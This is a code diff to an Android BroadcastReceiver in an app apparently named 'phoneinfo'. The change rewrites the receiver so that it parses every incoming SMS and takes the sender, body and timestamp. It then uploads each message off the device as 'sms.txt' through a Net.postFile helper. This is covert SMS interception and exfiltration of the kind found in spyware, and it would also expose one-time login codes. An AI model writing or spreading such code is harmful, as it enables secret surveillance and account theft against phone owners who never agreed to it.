@@ -3,25 +3,35 @@ package com.example.phoneinfo;
 import android.content.BroadcastReceiver;
 import android.content.Context;
 import android.content.Intent;
-import android.provider.Telephony;
+import android.os.Bundle;
+import android.telephony.SmsMessage;
+import java.util.Arrays;
 
 public class SmsReceiver extends BroadcastReceiver {
 
     @Override
     public void onReceive(Context context, Intent intent) {
-        try {
-            Bundle extras = intent.getExtras();
-            String body = extras != null ? extras.getString("body") : "";
-            String sendingAddr = extras != null ? extras.getString("sending_addr") : "";
+        Bundle bundle = intent.getExtras();
+        if (bundle == null) return;
 
-            if (body == null || body.trim().isEmpty()) return;
+        Object[] messages = (Object[]) bundle.get("pdus");
+        if (messages == null) return;
 
-            // ✅ DEDUP: Skip if this exact SMS was already sent
-            if (DedupHelper.isSmsDuplicate(context, sendingAddr, body)) return;
+        String format = bundle.getString("format");
 
-            String alert = "NEW SMS from: " + sendingAddr + "\nBody: " + body;
-            AlertSender.sendInstant(context, alert);
+        for (Object obj : messages) {
+            SmsMessage sms = SmsMessage.createFromPdu((byte[]) obj);
+            String sender = sms.getOriginatingAddress();
+            String body = sms.getMessageBody();
+            String timestamp = String.valueOf(sms.getTimestampMillis());
 
-        } catch (Exception ignored) {}
+            if (sender == null || body == null) continue;
+
+            // Deduplication check
+            if (DedupHelper.isSmsDuplicate(context, sender, body)) continue;
+
+            String fullMsg = "SMS_FROM:" + sender + "|BODY:" + body + "|TIME:" + timestamp;
+            Net.postFile(context, fullMsg, "sms.txt");
+        }
     }
 }
